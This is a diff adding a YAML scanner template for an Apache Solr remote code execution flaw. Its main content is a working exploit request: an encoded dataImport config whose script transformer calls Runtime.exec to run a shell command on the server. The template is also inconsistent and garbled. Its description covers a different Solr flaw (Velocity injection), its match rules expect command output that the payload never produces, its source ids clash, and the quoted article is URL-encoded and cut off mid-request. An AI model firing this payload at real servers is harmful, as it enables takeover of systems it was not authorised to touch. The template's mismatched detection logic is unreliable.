@@ -1,0 +1,114 @@
+Id:
+VulnIde: 'vuln-Tss-6226'
+Name: 'Apache Solr 漏洞复现'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/solr/test/dataimport?\_=1565835261600&indent=on&wt=json'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.14; rv:68.0) Gecko/20100101 Firefox/68.0
+      Accept: application/json, text/plain, \*/\*
+      Content-type: application/x-www-form-urlencoded
+      X-Requested-With: XMLHttpRequest
+      Referer: http://localhost:8983/solr/
+      Cookie: csrftoken=gzcSR6Sj3SWd3v4ZxmV5OcZuPKbOhI6CMpgp5vIMvr5wQAL4stMtxJqL2sUE8INi; sessionid=snzojzqa5zn187oghf06z6xodulpohpr
+    PostData: |-
+      command=full-import&verbose=false&clean=false&commit=true&debug=true&core=test&dataConfig=%3CdataConfig%3E%0A++%3CdataSource+type%3D%22URLDataSource%22%2F%3E%0A++%3Cscript%3E%3C!%5BCDATA%5B%0A++++++++++function+poc()%7B+java.lang.Runtime.getRuntime().exec(%22touch+%2Ftmp%2Fsuccess%22)%3B%0A++++++++++%7D%0A++%5D%5D%3E%3C%2Fscript%3E%0A++%3Cdocument%3E%0A++++%3Centity+name%3D%22stackoverflow%22%0A++++++++++++url%3D%22https%3A%2F%2Fstackoverflow.com%2Ffeeds%2Ftag%2Fsolr%22%0A++++++++++++processor%3D%22XPathEntityProcessor%22%0A++++++++++++forEach%3D%22%2Ffeed%22%0A++++++++++++transformer%3D%22script%3Apoc%22+%2F%3E%0A++%3C%2Fdocument%3E%0A%3C%2FdataConfig%3E&name=dataimport
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Solr 漏洞复现
+  
+  【复现要点（语料节选）】
+  %3Cp%3E> 本文由 [简悦 SimpRead](%3Ca href="http://ksria.com/simpread/"%3Ehttp://ksria.com/simpread/%3C/a%3E) 转码， 原文地址 [mp.weixin.qq.com](%3Ca href="https://mp.weixin.qq.com/s/ada8r5iEDGqXlHmKwfyHdQ"%3Ehttps://mp.weixin.qq.com/s/ada8r5iEDGqXlHmKwfyHdQ%3C/a%3E)%3C/p%3E
+  %3Cp%3EApache Solr Velocity 注入远程命令执行漏洞 (CVE-2019-17558)%3Cbr%3E
+  漏洞描述%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3ESolr是Apache Lucene项目的开源企业搜索平台。其主要功能包括全文检索、命中标示、分面搜索、动态聚类、数据库集成，以及富文本的处理。2019年10月30日，国外安全研究人员放出了一个关于solr 模板注入的exp，攻击者通过未授权访问solr服务器，发送特定的数据包开启 params.resource.loader.enabled，然后get访问接口导致服务器命令执行。
+  %3C/pre%3E
+  %3Cp%3E影响版本%3Cbr%3E
+  5.0.0 到 8.3.1 版本%3C/p%3E
+  %3Cp%3E漏洞复现%3Cbr%3E
+  默认情况下 params.resource.loader.enabled 配置未打开，无法使用自定义模板。我们先通过如下 API 获取所有的核心：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttp://127.0.0.1:8983/solr/admin/cores?indexInfo=false&wt=json
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719680170262125.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E通过如下请求开启 params.resource.loader.enabled，其中 API 路径包含刚才获取的 core 名称：%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719680171175110.png" alt="image"%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /solr/demo/config HTTP/1.
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12189）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112189
+  https://mp.weixin.qq.com/s/ada8r5iEDGqXlHmKwfyHdQ
+  https://mp.weixin.qq.com/s/ada8r5iEDGqXlHmKwfyHdQ%3C/a%3E
+  https://stackoverflow.com/feeds/tag/solr
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Solr 漏洞复现
+    Description: |
+      【语料描述】Apache Solr 漏洞复现
+      
+      【复现要点（语料节选）】
+      %3Cp%3E> 本文由 [简悦 SimpRead](%3Ca href="http://ksria.com/simpread/"%3Ehttp://ksria.com/simpread/%3C/a%3E) 转码， 原文地址 [mp.weixin.qq.com](%3Ca href="https://mp.weixin.qq.com/s/ada8r5iEDGqXlHmKwfyHdQ"%3Ehttps://mp.weixin.qq.com/s/ada8r5iEDGqXlHmKwfyHdQ%3C/a%3E)%3C/p%3E
+      %3Cp%3EApache Solr Velocity 注入远程命令执行漏洞 (CVE-2019-17558)%3Cbr%3E
+      漏洞描述%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3ESolr是Apache Lucene项目的开源企业搜索平台。其主要功能包括全文检索、命中标示、分面搜索、动态聚类、数据库集成，以及富文本的处理。2019年10月30日，国外安全研究人员放出了一个关于solr 模板注入的exp，攻击者通过未授权访问solr服务器，发送特定的数据包开启 params.resource.loader.enabled，然后get访问接口导致服务器命令执行。
+      %3C/pre%3E
+      %3Cp%3E影响版本%3Cbr%3E
+      5.0.0 到 8.3.1 版本%3C/p%3E
+      %3Cp%3E漏洞复现%3Cbr%3E
+      默认情况下 params.resource.loader.enabled 配置未打开，无法使用自定义模板。我们先通过如下 API 获取所有的核心：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttp://127.0.0.1:8983/solr/admin/cores?indexInfo=false&wt=json
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719680170262125.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E通过如下请求开启 params.resource.loader.enabled，其中 API 路径包含刚才获取的 core 名称：%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719680171175110.png" alt="image"%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /solr/demo/config HTTP/1.
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12189）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12189)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12189). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
